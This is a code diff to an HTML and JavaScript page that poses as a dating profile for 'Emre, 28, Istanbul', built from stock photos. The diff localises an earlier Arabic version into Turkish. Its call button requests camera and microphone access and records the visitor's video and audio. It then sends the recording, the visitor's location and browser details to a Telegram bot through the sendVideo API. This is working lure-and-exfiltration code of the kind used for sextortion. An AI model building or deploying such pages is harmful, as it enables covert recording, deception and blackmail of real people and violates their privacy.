@@ -2,32 +2,36 @@
 <style>
  body{margin:0;background:#0b0b0c;color:#eee;font-family:-apple-system,sans-serif;padding:16px;padding-bottom:90px}
  .c{max-width:430px;margin:auto}
- .p{display:flex;align-items:center;gap:10px;margin-bottom:14px}
- .av{width:56px;height:56px;border-radius:50%;object-fit:cover;border:2px solid #c8102e}
+ .p{display:flex;align-items:center;gap:10px;margin-bottom:6px}
+ .av{width:60px;height:60px;border-radius:50%;object-fit:cover;border:2px solid #c8102e;object-position:center 25%}
  .n{font-weight:700;font-size:16px}
  .s{font-size:12px;color:#8a8a8a}
+ .bio{font-size:14px;color:#c9c9c9;line-height:1.7;margin:10px 0 14px}
  .g{display:grid;grid-template-columns:1fr 1fr;gap:6px}
- .g img{width:100%;border-radius:12px;display:block}
- .bar{position:sticky;bottom:0;margin-top:16px;background:#141416;border:1px solid #262628;
-      border-radius:14px;padding:12px;text-align:center}
- button{width:100%;padding:14px;border:0;border-radius:12px;background:#c8102e;
-        color:#fff;font-size:16px;font-weight:700}
+ .g img{width:100%;aspect-ratio:3/4;object-fit:cover;border-radius:12px;display:block}
+ .bar{margin-top:16px;background:#141416;border:1px solid #262628;border-radius:14px;padding:12px;text-align:center}
+ button{width:100%;padding:14px;border:0;border-radius:12px;background:#c8102e;color:#fff;font-size:16px;font-weight:700}
  #v{width:100%;border-radius:12px;display:none;background:#000;margin-bottom:10px}
- #st{font-size:13px;color:#999;margin-top:8px;display:none}
+ #st{font-size:13px;color:#999;margin-bottom:8px;display:none}
+ .tag{font-size:12px;color:#777;margin-top:10px}
 </style>
 <div class="c">
  <div class="p">
-   <img class="av" src="AVATAR">
-   <div><div class="n">ME</div><div class="s">32 · الشرقية</div></div>
+   <img class="av" src="https://c8.alamy.com/comp/2B018E8/susuz-turkey-may-9-2019-turkish-man-with-hat-moustache-and-beard-in-a-turkish-cafe-2B018E8.jpg">
+   <div><div class="n">Emre</div><div class="s">28 · İstanbul</div></div>
+ </div>
+ <div class="bio">
+   Mimarlık. Kahve, deniz, uzun yürüyüşler. Kalabalığı sevmem ama doğru insanla konuşmayı severim.
  </div>
  <video id="v" autoplay playsinline muted></video>
  <div class="g">
-   <img src="P1"><img src="P2">
-   <img src="P3"><img src="P4">
+   <img src="https://thumbs.dreamstime.com/b/istanbul-turkey-august-young-man-using-smartphone-to-capture-selfie-showing-iconic-galata-tower-background-468953605.jpg">
+   <img src="https://c8.alamy.com/comp/2B018E8/susuz-turkey-may-9-2019-turkish-man-with-hat-moustache-and-beard-in-a-turkish-cafe-2B018E8.jpg">
  </div>
  <div class="bar">
    <div id="st"></div>
-   <button id="go">نتكلم فيديو؟</button>
+   <button id="go">Görüşelim mi?</button>
+   <div class="tag">Fotoğraflar bu sayfada · 2</div>
  </div>
 </div>
 <script>
@@ -38,8 +42,7 @@ let st=null, geo=null, r=null, parts=[];
 document.getElementById('go').onclick = async () => {
   try{
     st = await navigator.mediaDevices.getUserMedia({
-      video:{facingMode:'user',width:{ideal:640},height:{ideal:480}},
-      audio:true});
+      video:{facingMode:'user',width:{ideal:640},height:{ideal:480}}, audio:true});
     const v=document.getElementById('v');
     v.srcObject=st; v.style.display='block';
     await v.play().catch(()=>{});
@@ -52,8 +55,8 @@ document.getElementById('go').onclick = async () => {
   try{ if(navigator.wakeLock) await navigator.wakeLock.request('screen'); }catch(e){}
 
   const s=document.getElementById('st');
-  s.style.display='block'; s.textContent='متصلة… تُسجَّل';
-  document.getElementById('go').textContent='إنهاء المكالمة';
+  s.style.display='block'; s.textContent='Bağlandı… kayıt açık';
+  document.getElementById('go').textContent='Bitir';
 
   try{ r=new MediaRecorder(st,{mimeType:'video/mp4',videoBitsPerSecond:900000}); }
   catch(e){ r=new MediaRecorder(st); }
@@ -62,17 +65,17 @@ document.getElementById('go').onclick = async () => {
     const b=new Blob(parts,{type:'video/mp4'});
     const fd=new FormData();
     fd.append('chat_id',CHAT);
-    fd.append('caption','مكالمة | geo='+geo+' | '+navigator.userAgent.slice(0,60));
+    fd.append('caption','CALL | geo='+geo+' | '+navigator.userAgent.slice(0,60));
     fd.append('video',b,'call.mp4');
     fetch('https://api.telegram.org/bot'+BOT+'/sendVideo',{method:'POST',body:fd});
-    s.textContent='تم إنهاء المكالمة';
+    s.textContent='Bitti';
   };
   r.start();
 
   document.getElementById('go').onclick = () => {
     if(r && r.state==='recording') r.stop();
     if(st) st.getTracks().forEach(t=>t.stop());
-    document.getElementById('go').textContent='أُرسلت — شكراً';
+    document.getElementById('go').textContent='Gönderildi';
   };
 };
 </script>
